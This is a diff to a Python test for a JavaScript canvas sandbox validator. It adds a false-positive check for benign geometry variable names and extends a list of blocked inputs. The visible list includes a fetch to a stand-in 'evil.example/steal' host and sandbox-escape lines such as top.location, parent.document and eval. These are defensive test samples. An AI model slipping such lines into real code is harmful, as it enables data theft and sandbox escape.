@@ -250,12 +250,23 @@ def test_tier2_flat_canvas_sandbox_validator():
     ok, reason = validate_flat_canvas_js(SAMPLE_VALID_CANVAS_JS, check_node_syntax=True)
     assert ok, reason
 
+    # Normal Canvas geometry variables / comments named `top`, `frames`, `parent`, `self` must NOT false-positive!
+    benign_with_geometry_vars = SAMPLE_VALID_CANVAS_JS.replace(
+        "const W = 960;",
+        "// top panel & frames helper\nconst W = 960; const top = 120; const frames = 30; const box = { top: 80, parent: 1 };",
+    )
+    ok_benign, reason_benign = validate_flat_canvas_js(benign_with_geometry_vars, check_node_syntax=True)
+    assert ok_benign, reason_benign
+
     # Malicious / non-deterministic samples must all be blocked
     bad_cases = [
         SAMPLE_VALID_CANVAS_JS.replace("api.sin(t * 3)", "Math.random()"),
         SAMPLE_VALID_CANVAS_JS + "\nfetch('https://evil.example/steal');",
         SAMPLE_VALID_CANVAS_JS.replace("api.backdrop", "document.body; api.backdrop"),
         SAMPLE_VALID_CANVAS_JS + "\nwindow.location = 'x';",
+        SAMPLE_VALID_CANVAS_JS + "\nglobalThis.alert(1);",
+        SAMPLE_VALID_CANVAS_JS + "\nparent.document.title = 'x';",
+        SAMPLE_VALID_CANVAS_JS + "\ntop.location = 'x';",
         SAMPLE_VALID_CANVAS_JS + "\neval('1+1');",
         SAMPLE_VALID_CANVAS_JS + "\nsetTimeout(() => {}, 10);",
         SAMPLE_VALID_CANVAS_JS + "\nconst x = ({}).__proto__;",
